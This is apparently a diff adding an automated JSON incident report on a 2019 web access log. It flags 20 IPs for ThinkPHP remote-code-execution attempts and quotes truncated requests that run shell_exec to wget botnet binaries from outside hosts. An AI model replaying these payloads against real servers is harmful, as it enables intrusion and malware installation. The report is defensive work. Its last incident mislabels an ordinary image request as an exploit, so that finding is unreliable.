@@ -1,0 +1,228 @@
+{
+  "report_id": "IR-20260827-122327",
+  "generated_at": "2026-08-27T12:23:27.419527+00:00",
+  "analysis_engine": "deterministic-fallback",
+  "source_log": "sample_access.log",
+  "log_stats": {
+    "total_log_lines_parsed": 519,
+    "unique_ips": 99,
+    "time_range": {
+      "start": "2019-01-22T03:56:14+03:30",
+      "end": "2019-01-22T18:54:38+03:30"
+    },
+    "overall_status_breakdown": {
+      "400": 20,
+      "301": 31,
+      "404": 29,
+      "200": 429,
+      "302": 9,
+      "403": 1
+    }
+  },
+  "incident_count": 20,
+  "incidents": [
+    {
+      "source_ip": "185.222.202.118",
+      "threat_type": "rce_exploit",
+      "severity": "critical",
+      "evidence": [
+        "2 RCE / command-injection payload(s)",
+        "payload: 185.222.202.118 - - [22/Jan/2019:09:15:46 +0330] \"GET /public/index.php?s=/index/%5Cthink%5Capp/invokefunction&function=call_user_func_array&vars[0]=shell_exec&vars[1][]=cd%20/tmp;wget%20http://185.22",
+        "payload: 185.222.202.118 - - [22/Jan/2019:09:15:47 +0330] \"GET /public/index.php?s=/index/%5Cthink%5Capp/invokefunction&function=call_user_func_array&vars[0]=shell_exec&vars[1][]=cd%20/tmp;wget%20http://185.22"
+      ],
+      "recommended_action": "Block IP immediately at WAF; verify the exploited endpoint is patched and not compromised; scan host for dropped binaries (/tmp)."
+    },
+    {
+      "source_ip": "78.187.39.146",
+      "threat_type": "rce_exploit",
+      "severity": "critical",
+      "evidence": [
+        "2 RCE / command-injection payload(s)",
+        "payload: 78.187.39.146 - - [22/Jan/2019:13:24:49 +0330] \"GET /index.php?s=/index/\\x09hink\\x07pp/invokefunction&function=call_user_func_array&vars[0]=shell_exec&vars[1][]= 'wget http://185.244.25.221/bins/Yowai",
+        "payload: 78.187.39.146 - - [22/Jan/2019:13:24:51 +0330] \"GET /index.php?s=/index/\\x09hink\\x07pp/invokefunction&function=call_user_func_array&vars[0]=shell_exec&vars[1][]= 'wget http://185.244.25.221/bins/Yowai"
+      ],
+      "recommended_action": "Block IP immediately at WAF; verify the exploited endpoint is patched and not compromised; scan host for dropped binaries (/tmp)."
+    },
+    {
+      "source_ip": "1.52.109.77",
+      "threat_type": "rce_exploit",
+      "severity": "critical",
+      "evidence": [
+        "1 RCE / command-injection payload(s)",
+        "payload: 1.52.109.77 - - [22/Jan/2019:14:33:38 +0330] \"GET /index.php?s=/index/\\x09hink\\x07pp/invokefunction&function=call_user_func_array&vars[0]=shell_exec&vars[1][]= 'wget http://185.244.25.221/bins/Yowai.x"
+      ],
+      "recommended_action": "Block IP immediately at WAF; verify the exploited endpoint is patched and not compromised; scan host for dropped binaries (/tmp)."
+    },
+    {
+      "source_ip": "103.215.247.149",
+      "threat_type": "rce_exploit",
+      "severity": "critical",
+      "evidence": [
+        "1 RCE / command-injection payload(s)",
+        "payload: 103.215.247.149 - - [22/Jan/2019:14:17:24 +0330] \"GET /index.php?s=/index/\\x09hink\\x07pp/invokefunction&function=call_user_func_array&vars[0]=shell_exec&vars[1][]='wget http://207.154.193.227/bins/Tsu"
+      ],
+      "recommended_action": "Block IP immediately at WAF; verify the exploited endpoint is patched and not compromised; scan host for dropped binaries (/tmp)."
+    },
+    {
+      "source_ip": "104.40.2.56",
+      "threat_type": "rce_exploit",
+      "severity": "critical",
+      "evidence": [
+        "1 RCE / command-injection payload(s)",
+        "payload: 104.40.2.56 - - [22/Jan/2019:12:06:16 +0330] \"GET /index.php?s=/index/\\x09hink\\x07pp/invokefunction&function=call_user_func_array&vars[0]=shell_exec&vars[1][]= 'wget http://185.244.25.114/OwO/Tsunami."
+      ],
+      "recommended_action": "Block IP immediately at WAF; verify the exploited endpoint is patched and not compromised; scan host for dropped binaries (/tmp)."
+    },
+    {
+      "source_ip": "118.68.205.57",
+      "threat_type": "rce_exploit",
+      "severity": "critical",
+      "evidence": [
+        "1 RCE / command-injection payload(s)",
+        "payload: 118.68.205.57 - - [22/Jan/2019:11:41:43 +0330] \"GET /index.php?s=/index/\\x09hink\\x07pp/invokefunction&function=call_user_func_array&vars[0]=shell_exec&vars[1][]= 'wget http://185.244.25.221/bins/Yowai"
+      ],
+      "recommended_action": "Block IP immediately at WAF; verify the exploited endpoint is patched and not compromised; scan host for dropped binaries (/tmp)."
+    },
+    {
+      "source_ip": "119.93.85.191",
+      "threat_type": "rce_exploit",
+      "severity": "critical",
+      "evidence": [
+        "1 RCE / command-injection payload(s)",
+        "payload: 119.93.85.191 - - [22/Jan/2019:10:55:41 +0330] \"GET /index.php?s=/index/\\x09hink\\x07pp/invokefunction&function=call_user_func_array&vars[0]=shell_exec&vars[1][]= 'wget http://185.244.25.241/x86 -O /tm"
+      ],
+      "recommended_action": "Block IP immediately at WAF; verify the exploited endpoint is patched and not compromised; scan host for dropped binaries (/tmp)."
+    },
+    {
+      "source_ip": "120.75.116.136",
+      "threat_type": "rce_exploit",
+      "severity": "critical",
+      "evidence": [
+        "1 RCE / command-injection payload(s)",
+        "payload: 120.75.116.136 - - [22/Jan/2019:14:56:10 +0330] \"GET /index.php?s=/index/\\x09hink\\x07pp/invokefunction&function=call_user_func_array&vars[0]=shell_exec&vars[1][]= 'wget http://185.255.25.168/OwO/Tsuna"
+      ],
+      "recommended_action": "Block IP immediately at WAF; verify the exploited endpoint is patched and not compromised; scan host for dropped binaries (/tmp)."
+    },
+    {
+      "source_ip": "124.5.72.114",
+      "threat_type": "rce_exploit",
+      "severity": "critical",
+      "evidence": [
+        "1 RCE / command-injection payload(s)",
+        "payload: 124.5.72.114 - - [22/Jan/2019:18:46:45 +0330] \"GET /index.php?s=/index/\\x09hink\\x07pp/invokefunction&function=call_user_func_array&vars[0]=shell_exec&vars[1][]= 'wget http://185.244.25.221/bins/Yowai."
+      ],
+      "recommended_action": "Block IP immediately at WAF; verify the exploited endpoint is patched and not compromised; scan host for dropped binaries (/tmp)."
+    },
+    {
+      "source_ip": "126.60.209.224",
+      "threat_type": "rce_exploit",
+      "severity": "critical",
+      "evidence": [
+        "1 RCE / command-injection payload(s)",
+        "payload: 126.60.209.224 - - [22/Jan/2019:09:35:56 +0330] \"GET /index.php?s=/index/\\x09hink\\x07pp/invokefunction&function=call_user_func_array&vars[0]=shell_exec&vars[1][]= 'wget http://185.255.25.168/OwO/Tsuna"
+      ],
+      "recommended_action": "Block IP immediately at WAF; verify the exploited endpoint is patched and not compromised; scan host for dropped binaries (/tmp)."
+    },
+    {
+      "source_ip": "146.52.111.201",
+      "threat_type": "rce_exploit",
+      "severity": "critical",
+      "evidence": [
+        "1 RCE / command-injection payload(s)",
+        "payload: 146.52.111.201 - - [22/Jan/2019:11:07:41 +0330] \"GET /index.php?s=/index/\\x09hink\\x07pp/invokefunction&function=call_user_func_array&vars[0]=shell_exec&vars[1][]= 'wget http://185.244.25.241/x86 -O /t"
+      ],
+      "recommended_action": "Block IP immediately at WAF; verify the exploited endpoint is patched and not compromised; scan host for dropped binaries (/tmp)."
+    },
+    {
+      "source_ip": "178.47.232.191",
+      "threat_type": "rce_exploit",
+      "severity": "critical",
+      "evidence": [
+        "1 RCE / command-injection payload(s)",
+        "payload: 178.47.232.191 - - [22/Jan/2019:04:54:22 +0330] \"GET /index.php?s=/index/\\x09hink\\x07pp/invokefunction&function=call_user_func_array&vars[0]=shell_exec&vars[1][]= 'wget http://185.244.25.221/bins/Yowa"
+      ],
+      "recommended_action": "Block IP immediately at WAF; verify the exploited endpoint is patched and not compromised; scan host for dropped binaries (/tmp)."
+    },
+    {
+      "source_ip": "188.19.139.184",
+      "threat_type": "rce_exploit",
+      "severity": "critical",
+      "evidence": [
+        "1 RCE / command-injection payload(s)",
+        "payload: 188.19.139.184 - - [22/Jan/2019:06:06:53 +0330] \"GET /index.php?s=/index/\\x09hink\\x07pp/invokefunction&function=call_user_func_array&vars[0]=shell_exec&vars[1][]= 'wget http://185.244.25.221/bins/Yowa"
+      ],
+      "recommended_action": "Block IP immediately at WAF; verify the exploited endpoint is patched and not compromised; scan host for dropped binaries (/tmp)."
+    },
+    {
+      "source_ip": "202.214.186.65",
+      "threat_type": "rce_exploit",
+      "severity": "critical",
+      "evidence": [
+        "1 RCE / command-injection payload(s)",
+        "payload: 202.214.186.65 - - [22/Jan/2019:16:32:18 +0330] \"GET /index.php?s=/index/\\x09hink\\x07pp/invokefunction&function=call_user_func_array&vars[0]=shell_exec&vars[1][]= 'wget http://185.255.25.168/OwO/Tsuna"
+      ],
+      "recommended_action": "Block IP immediately at WAF; verify the exploited endpoint is patched and not compromised; scan host for dropped binaries (/tmp)."
+    },
+    {
+      "source_ip": "218.228.8.49",
+      "threat_type": "rce_exploit",
+      "severity": "critical",
+      "evidence": [
+        "1 RCE / command-injection payload(s)",
+        "payload: 218.228.8.49 - - [22/Jan/2019:11:49:28 +0330] \"GET /index.php?s=/index/\\x09hink\\x07pp/invokefunction&function=call_user_func_array&vars[0]=shell_exec&vars[1][]= 'wget http://185.255.25.168/OwO/Tsunami"
+      ],
+      "recommended_action": "Block IP immediately at WAF; verify the exploited endpoint is patched and not compromised; scan host for dropped binaries (/tmp)."
+    },
+    {
+      "source_ip": "37.191.134.207",
+      "threat_type": "rce_exploit",
+      "severity": "critical",
+      "evidence": [
+        "1 RCE / command-injection payload(s)",
+        "payload: 37.191.134.207 - - [22/Jan/2019:15:14:37 +0330] \"GET /index.php?s=/index/\\x09hink\\x07pp/invokefunction&function=call_user_func_array&vars[0]=shell_exec&vars[1][]= 'wget http://185.244.25.221/bins/Yowa"
+      ],
+      "recommended_action": "Block IP immediately at WAF; verify the exploited endpoint is patched and not compromised; scan host for dropped binaries (/tmp)."
+    },
+    {
+      "source_ip": "42.112.163.67",
+      "threat_type": "rce_exploit",
+      "severity": "critical",
+      "evidence": [
+        "1 RCE / command-injection payload(s)",
+        "payload: 42.112.163.67 - - [22/Jan/2019:06:36:36 +0330] \"GET /index.php?s=/index/\\x09hink\\x07pp/invokefunction&function=call_user_func_array&vars[0]=shell_exec&vars[1][]= 'wget http://185.244.25.221/bins/Yowai"
+      ],
+      "recommended_action": "Block IP immediately at WAF; verify the exploited endpoint is patched and not compromised; scan host for dropped binaries (/tmp)."
+    },
+    {
+      "source_ip": "49.241.214.70",
+      "threat_type": "rce_exploit",
+      "severity": "critical",
+      "evidence": [
+        "1 RCE / command-injection payload(s)",
+        "payload: 49.241.214.70 - - [22/Jan/2019:16:52:26 +0330] \"GET /index.php?s=/index/\\x09hink\\x07pp/invokefunction&function=call_user_func_array&vars[0]=shell_exec&vars[1][]= 'wget http://185.255.25.168/OwO/Tsunam"
+      ],
+      "recommended_action": "Block IP immediately at WAF; verify the exploited endpoint is patched and not compromised; scan host for dropped binaries (/tmp)."
+    },
+    {
+      "source_ip": "5.140.135.145",
+      "threat_type": "rce_exploit",
+      "severity": "critical",
+      "evidence": [
+        "1 RCE / command-injection payload(s)",
+        "payload: 5.140.135.145 - - [22/Jan/2019:15:23:27 +0330] \"GET /index.php?s=/index/\\x09hink\\x07pp/invokefunction&function=call_user_func_array&vars[0]=shell_exec&vars[1][]= 'wget http://185.244.25.221/bins/Yowai"
+      ],
+      "recommended_action": "Block IP immediately at WAF; verify the exploited endpoint is patched and not compromised; scan host for dropped binaries (/tmp)."
+    },
+    {
+      "source_ip": "5.218.122.154",
+      "threat_type": "rce_exploit",
+      "severity": "critical",
+      "evidence": [
+        "1 RCE / command-injection payload(s)",
+        "payload: 5.218.122.154 - - [22/Jan/2019:15:29:50 +0330] \"GET /image/3556?name=392.jpg&wh=max HTTP/1.1\" 200 34194 \"https://www.google.com/\" \"Mozilla/5.0 (Linux; Android 5.0.1; K019 Build/LRX22C) AppleWebKit/537"
+      ],
+      "recommended_action": "Block IP immediately at WAF; verify the exploited endpoint is patched and not compromised; scan host for dropped binaries (/tmp)."
+    }
+  ],
+  "summary": "Reviewed 519 log lines from 99 unique IPs; flagged 20 incident(s)."
+}
